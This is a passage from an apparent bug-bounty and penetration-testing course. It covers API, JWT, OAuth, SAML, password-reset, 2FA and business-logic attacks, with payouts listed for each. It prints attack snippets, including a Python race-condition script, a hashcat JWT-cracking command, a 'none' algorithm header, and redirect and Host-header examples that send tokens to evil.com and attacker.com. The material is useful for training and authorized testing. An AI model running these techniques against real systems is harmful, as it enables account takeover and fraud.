+**REST APIs:**
+```
+GET /api/v1/users/123          # Read user 123
+POST /api/v1/users             # Create new user
+PUT /api/v1/users/123          # Update user 123
+DELETE /api/v1/users/123       # Delete user 123
+```
+Key characteristic: Resources identified by URL. State transferred via JSON in body.
+
+**GraphQL APIs:**
+```graphql
+# Single endpoint, flexible queries
+query {
+  user(id: "123") {
+    name
+    email
+    role        # You control which fields you request
+  }
+}
+```
+Key characteristic: One endpoint (`/graphql`). Client specifies what data it wants. This flexibility creates unique attack surface.
+
+**SOAP APIs:**
+XML-based, older, common in enterprise. Identified by WSDL (Web Service Description Language) files. Still prevalent in Indian banking and government systems.
+
+**OWASP API Security Top 10 (2023) — Detailed:**
+
+**API1: Broken Object Level Authorization (BOLA) — API's version of IDOR:**
+Every REST API endpoint that returns or modifies an object by ID should be tested for BOLA.
+```
+# User A's request:
+GET /api/orders/ORD-5001
+
+# Test: Use User B's session to request User A's order:
+GET /api/orders/ORD-5001  [with User B's token]
+
+# If you get User A's order data — BOLA confirmed
+```
+This is the #1 API finding in bug bounty. Methodically test every endpoint.
+
+**API2: Broken Authentication:**
+JWT vulnerabilities, API key leakage, weak token generation. Covered in Module 2.3.
+
+**API3: Broken Object Property Level Authorization (Mass Assignment):**
+When you POST to create/update an object, the API may accept additional fields that the developer didn't intend to be user-controllable.
+```json
+// Developer expects you to send:
+{"name": "John", "email": "john@example.com"}
+
+// You send:
+{"name": "John", "email": "john@example.com", "role": "admin", "is_verified": true, "credit_balance": 10000}
+
+// If the API applies all provided fields to the database record — Mass Assignment
+```
+How to find it: Look at GET responses for extra fields (role, isAdmin, credits). Try sending those fields in POST/PUT requests.
+
+**API5: Broken Function Level Authorization:**
+Regular users accessing admin functionality.
+```
+# Regular user endpoint:
+GET /api/v1/users/me
+
+# Admin endpoint — try accessing as regular user:
+GET /api/v1/admin/users          # List all users
+POST /api/v1/admin/users/123/ban # Ban a user
+DELETE /api/v1/admin/users/456   # Delete a user
+```
+How to find admin endpoints: Check JavaScript files, API documentation, Wayback Machine URLs.
+
+**API8: Security Misconfiguration — GraphQL Introspection:**
+GraphQL's introspection feature lets you query the schema — it tells you every type, every field, every query available in the API. In production, this should be disabled. If it is not:
+```graphql
+# Introspection query — reveals the entire API:
+{
+  __schema {
+    types {
+      name
+      fields {
+        name
+        type {
+          name
+        }
+      }
+    }
+  }
+}
+```
+Use this to discover hidden fields like `isAdmin`, `internalNote`, `creditCard`.
+
+**GraphQL-Specific Attacks:**
+
+*Batching attacks (Rate limit bypass):*
+```graphql
+# Send 100 login attempts in a single HTTP request:
+[
+  {"query": "mutation { login(user: \"admin\", pass: \"pass1\") { token } }"},
+  {"query": "mutation { login(user: \"admin\", pass: \"pass2\") { token } }"},
+  ...100 more...
+]
+```
+Rate limiting per HTTP request, not per query — each request contains 100 attempts.
+
+*Field duplication:*
+```graphql
+{user { email email email email ... }}  # 1000 times
+```
+Can cause DoS — only use this in authorized engagements.
+
+**API Testing Workflow — Postman/Insomnia:**
+
+1. Import the API into Postman (from OpenAPI/Swagger spec if available, or manually)
+2. Set up environment variables: `base_url`, `user_token`, `admin_token`, `victim_user_id`
+3. For every endpoint, run the authorization matrix:
+   - Authenticated as User A, access User A's resource ✓ (normal)
+   - Authenticated as User A, access User B's resource? (BOLA test)
+   - Unauthenticated, access any resource? (broken auth)
+   - Authenticated as regular user, access admin endpoint? (privilege escalation)
+
+**Practice Lab:**
+`crapi.apisec.ai` — Completely Ridiculous API (deliberately vulnerable). This is the dedicated API security practice platform. Set it up locally. Solve all challenges. This alone covers API1-10.
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* BOLA on an API: P1-P2 ($1,000-$10,000). Mass Assignment giving admin role: P1. GraphQL introspection on a sensitive API: P2-P3 ($200-$2,000). API testing is now more valuable per hour than web testing for hunters with this skill.
+- *VAPT Freelance:* "API Security Assessment" is a distinct, billable service line. You can charge ₹15,000-40,000 extra for an API security review as part of a VAPT engagement. Any client building a mobile app has an API that needs testing.
+
+---
+
+### MODULE 2.2 — JAVASCRIPT ANALYSIS & CLIENT-SIDE RECON
+
+**Why JavaScript is a Gold Mine:**
+Modern web applications are React, Angular, or Vue SPAs (Single Page Applications). 70% of application logic runs in JavaScript in the user's browser. Developers frequently:
+- Hardcode API keys and secrets during development and forget to remove them
+- Define API endpoints in JavaScript router files
+- Include admin routes in the client-side bundle even if the UI doesn't show them
+- Leave debug/developer comments with sensitive information
+
+Most hunters test what they see in the browser. You will find what the browser is hiding in the JavaScript.
+
+**Step 1 — JavaScript File Discovery:**
+
+```bash
+# Method 1: Browser DevTools (F12) → Sources tab
+# Look for: main.js, app.js, chunk.[hash].js, vendor.js
+
+# Method 2: LinkFinder — automated JS endpoint extraction
+python3 linkfinder.py -i https://target.com -d -o results.html
+# -d: crawl domain for all JS files
+
+# Method 3: Wayback Machine for historical JS files:
+gau target.com | grep "\.js$"
+waybackurls target.com | grep "\.js$"
+# Historical JS files may expose endpoints that were removed but APIs still work
+```
+
+**Step 2 — Making Minified JavaScript Readable:**
+
+Minified JS is one line, variable names are single letters — unreadable. Use:
+- Browser DevTools: Sources tab → `{}` button (Pretty Print) at bottom left
+- Online: `beautifier.io` or `js-beautify` CLI
+- `prettier --parser babel ugly.min.js > readable.js`
+
+**Step 3 — Secret Hunting in JavaScript:**
+
+Pattern-based manual search:
+```bash
+# Search for common secret patterns:
+grep -r "api_key\|apikey\|api-key" --include="*.js" .
+grep -r "secret\|password\|passwd\|token" --include="*.js" .
+grep -r "Authorization: Bearer" --include="*.js" .
+grep -r "aws_access\|AWS_ACCESS\|S3_BUCKET" --include="*.js" .
+
+# Search for hardcoded URLs and endpoints:
+grep -r "http://\|https://" --include="*.js" . | grep -v "node_modules"
+```
+
+**Automated: SecretFinder:**
+```bash
+python3 SecretFinder.py -i https://target.com/main.js -o results.html
+# Automatically finds API keys, tokens, secrets using regex patterns
+```
+
+**Step 4 — SPA (Single Page Application) Attack Surface:**
+
+React/Angular/Vue apps define routes in JavaScript. The UI may not show a link to `/admin`, but the route is defined in the JavaScript bundle. Extract and test all routes:
+
+```javascript
+// In React Router, routes look like:
+<Route path="/admin/users" component={AdminUsers} />
+<Route path="/internal/reports" component={Reports} />
+// These paths are in your JS bundle — access them directly even if no link exists
+```
+
+**Step 5 — DOM-Based Vulnerabilities:**
+
+DOM XSS occurs when JavaScript reads attacker-controlled data and writes it to the DOM unsafely. The vulnerable sinks are:
+```javascript
+element.innerHTML = location.hash.slice(1)    // Reading URL fragment
+document.write(decodeURIComponent(location.search))  // Reading URL params
+eval(location.hash)                           // Never see this, but it happens
+```
+
+**Prototype Pollution (Advanced DOM Attack):**
+JavaScript objects inherit from `Object.prototype`. If you can set a property on `Object.prototype`, it affects all objects. Exploitable when:
+```javascript
+function merge(target, source) {
+    for (let key in source) {
+        target[key] = source[key]  // No check if key is "__proto__"
+    }
+}
+// You provide: {"__proto__": {"isAdmin": true}}
+// Now every object has isAdmin: true
+```
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Hardcoded AWS key: P1 ($2,000-$10,000). Hardcoded API key with write access: P1-P2. Hidden admin endpoint exposed in JS: P1-P2. DOM XSS: P3-P1 depending on impact. JavaScript analysis consistently turns up findings that other hunters miss entirely because they never look at source.
+- *VAPT Freelance:* "Client-Side Security Review" is an add-on service. Finding API keys hardcoded in a client's JavaScript is a CISO-level red flag that generates urgent remediation work.
+
+---
+
+### MODULE 2.3 — AUTHENTICATION & AUTHORIZATION DEEP DIVE
+
+**JWT (JSON Web Token) Attacks:**
+
+JWTs are three base64-encoded parts: `header.payload.signature`
+
+The header specifies the algorithm used to sign the token. The server verifies the signature to confirm the token is authentic.
+
+**Attack 1 — Algorithm None:**
+```json
+// Original header:
+{"alg": "HS256", "typ": "JWT"}
+
+// Attacked header:
+{"alg": "none", "typ": "JWT"}
+```
+Change the algorithm to "none," remove the signature, and some vulnerable servers accept the token without verification. You can forge any payload.
+
+**Attack 2 — Algorithm Confusion (RS256 to HS256):**
+RS256 uses asymmetric keys — private key signs, public key verifies. HS256 uses symmetric key — same key signs and verifies. The server's public key is often publicly available. If you change alg from RS256 to HS256 and sign the token with the server's public key as the HS256 secret — some servers accept it.
+
+**Attack 3 — JWT Secret Brute Force:**
+HS256-signed tokens can have weak secrets:
+```bash
+hashcat -a 0 -m 16500 eyJ... /usr/share/wordlists/rockyou.txt
+# -m 16500 is the JWT hash type in hashcat
+# If the secret is found, you can forge any token
+```
+
+**Attack 4 — JWK Injection / JWT Header Parameter Injection:**
+The JWT header can specify a `jwk` (public key) or `jku` (URL to fetch public key from). A vulnerable server uses whatever key is provided instead of its own configured key. You generate your own key pair, provide your public key in the JWT header, sign with your private key — server verifies with your public key and accepts the forged token.
+
+Use Burp Suite's JWT Editor extension for all of these attacks — it handles the cryptography.
+
+**OAuth 2.0 Attacks — The Highest-Value Auth Target:**
+
+OAuth is used for "Login with Google/Facebook/GitHub." When misconfigured, it leads to account takeover.
+
+**Attack 1 — redirect_uri Manipulation:**
+```
+# Legitimate OAuth flow:
+/oauth/authorize?client_id=app123&redirect_uri=https://legitimateapp.com/callback&...
+
+# Attack — change redirect_uri to attacker-controlled:
+/oauth/authorize?client_id=app123&redirect_uri=https://evil.com/steal&...
+
+# If the server redirects to evil.com with the authorization code,
+# attacker exchanges the code for an access token → account takeover
+```
+
+**Attack 2 — State Parameter Missing/Weak:**
+The state parameter prevents CSRF in OAuth. If it is absent or predictable:
+1. Attacker initiates OAuth flow, gets authorization URL
+2. Attacker tricks victim into clicking the URL (victim authorizes attacker's account)
+3. Victim's account is linked to attacker's identity → account takeover
+
+**Attack 3 — Token Leakage via Referrer:**
+If the access token appears in the URL and the application loads external resources (analytics, CDNs), the token leaks in the Referer header to those external services.
+
+**SAML Attacks (Enterprise SSO):**
+
+SAML is XML-based authentication used in enterprise. Common attacks:
+- **XML Signature Wrapping:** Duplicate the valid signature, move it to wrap your forged data. Parser validates the signature on the original element but uses your forged element's data.
+- **Comment Injection:** `user@company.com<!---->@attacker.com` — some parsers see `user@company.com`, others see the full string.
+
+**Password Reset Vulnerabilities:**
+
+*Host Header Injection in Reset Emails:*
+```
+# Normal reset request:
+Host: legitimate.com
+
+# Attacked request:
+Host: attacker.com
+
+# If the reset email says "Click here: https://attacker.com/reset?token=abc"
+# Victim clicks it, their reset token goes to attacker.com
+```
+
+*Token Predictability:*
+If reset tokens are based on timestamp, username, or any predictable value, they can be forged.
+
+*Token Reuse:*
+A reset token should expire after use. If it does not — once obtained (via IDOR of another user's reset request, for example), it can be used later.
+
+**2FA/MFA Bypass:**
+
+- Direct endpoint access: Complete 2FA on your account, note the endpoint. Try accessing it directly on victim's account, skipping 2FA step.
+- Code reuse: If the same code can be used multiple times → brute force.
+- Response manipulation: 2FA verify returns `{"success": false}`. Change to `{"success": true}` in Burp before it reaches the browser. Some applications trust the response.
+- Backup codes: If backup codes are generated predictably or if there are too few (6-digit codes), they can be brute-forced.
+
+**Practice Labs:**
+- PortSwigger Authentication labs (23 labs — do all of them)
+- PortSwigger OAuth labs (6 labs)
+- JWT.io for understanding token structure before attacking
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* JWT algorithm confusion → account takeover: P1 ($5,000-$30,000). OAuth redirect_uri bypass → ATO: P1 ($5,000-$20,000+). These are consistently in the top-paid findings on HackerOne. Password reset flaws: P2-P1 ($1,000-$10,000).
+- *VAPT Freelance:* Authentication flaws in a client's system are CTO-level findings. One authentication bypass in a VAPT justifies the entire engagement fee.
+
+---
+
+### MODULE 2.4 — BUSINESS LOGIC TESTING: THE UNTOOLABLE ART
+
+**Why This Cannot Be Learned from a Checklist:**
+Business logic flaws are application-specific. No tool finds them because they require understanding what the application is *supposed* to do, then identifying where the logic can be *abused*. Automated scanners test for known vulnerability patterns. Business logic flaws are not patterns — they are design mistakes. Humans find them. You need to think like a customer who is also a criminal.
+
+**Framework for Business Logic Testing:**
+
+Step 1: Understand the application's intended behavior thoroughly before you attack.
+- What does each feature do?
+- What are the monetary/value flows? (Checkout, subscriptions, refunds, referrals)
+- What are the privilege levels? (Guest, user, premium, admin)
+- What is the sequence of operations? (Cart → Checkout → Payment → Confirmation)
+
+Step 2: For every flow, ask: "What if I skip this step? What if I do it twice? What if I do it in reverse order? What if I do it simultaneously from two tabs?"
+
+**Concrete Attack Categories:**
+
+**Price/Value Manipulation:**
+```
+# E-commerce checkout:
+POST /api/cart/update
+{"item_id": "laptop", "quantity": 1, "price": 999.99}
+
+# Attack: change price in the request:
+{"item_id": "laptop", "quantity": 1, "price": 0.01}
+
+# If the server trusts the client-provided price → you buy a laptop for 1 cent
+```
+
+Also: negative quantities for refunds without return, discount code stacking when only one should apply.
+
+**Workflow Step Skipping:**
+```
+# Normal flow:
+Step 1: Add items to cart
+Step 2: Enter shipping address
+Step 3: Enter payment info
+Step 4: Confirm order
+
+# Attack: What if you go directly from Step 1 to Step 4?
+# Capture the Step 4 confirm request. Use it without completing Step 3.
+# Some applications: process the order, charge a stored card but skip validation
+```
+
+**Race Conditions (Double-Spend Attacks):**
+A race condition occurs when two requests execute simultaneously and both pass a check that only one should pass.
+
+Classic example: Gift card redemption
+- Normal: Redeem $50 gift card → balance deducted → $50 credit added
+- Attack: Send 50 simultaneous requests to redeem the same card
+- If the "check balance" and "deduct balance" operations are not atomic, multiple requests pass the check before any deduction occurs → $2,500 credit from a $50 card
+
+```python
+# Python implementation of race condition attack:
+import threading
+import requests
+
+def redeem(session_token, card_code):
+    requests.post('https://target.com/api/redeem',
+                  headers={'Authorization': f'Bearer {session_token}'},
+                  json={'code': card_code})
+
+# 50 simultaneous requests:
+threads = [threading.Thread(target=redeem, args=(token, 'GIFT50-XYZ')) for _ in range(50)]
+for t in threads: t.start()
+for t in threads: t.join()
+```
+
+Burp Suite Pro has a "Send group in parallel" feature designed for race condition testing.
+
+**Account Takeover Chains:**
+Complex ATO often requires chaining multiple "medium" severity bugs:
+```
+Chain example:
+1. IDOR: You can view any user's email address (low severity alone)
+2. Password reset doesn't verify email ownership (medium alone)
+3. Chain: Use IDOR to get victim's email → trigger password reset → receive reset link
+
+= Full account takeover (Critical)
+```
+
+**Coupon/Referral Abuse:**
+- Referral code reuse: Using your own referral code when signing up with a different email
+- Coupon stacking: Multiple coupons on a single order
+- Coupon code prediction: If codes are generated sequentially or based on timestamp
+
+**Skill-to-Dollar Mapping:**
+- *Bug Bounty:* Race condition leading to financial gain: P1 ($5,000-$25,000). Workflow bypass: P2-P1 ($1,000-$15,000). Price manipulation: P2-P1 ($2,000-$20,000). Business logic bugs on e-commerce and fintech programs are extremely high-paying.
+- *VAPT Freelance:* Business logic testing is where you differentiate yourself from tool-running juniors. Charge 30-40% more for engagements where you specifically test business logic. Document each test case — "We tested the checkout flow for price manipulation by modifying the price parameter in the cart update request. Result: Vulnerable."
+- *Practice:* PortSwigger Business Logic Vulnerability labs (12 labs). PortSwigger Race Condition labs (6 labs — very recent, covering the latest techniques). Set up a WooCommerce or Shopify dev store and test it yourself.
+
+---
+
+*[End of Part 1 — Phase 0 through Phase 2. Part 2 covers: Recon & OSINT Mastery, Active Directory & Infrastructure, Professional Report Writing, Portfolio Building, Financial Strategy & Monetization, and the Elite Specialization Track.]*
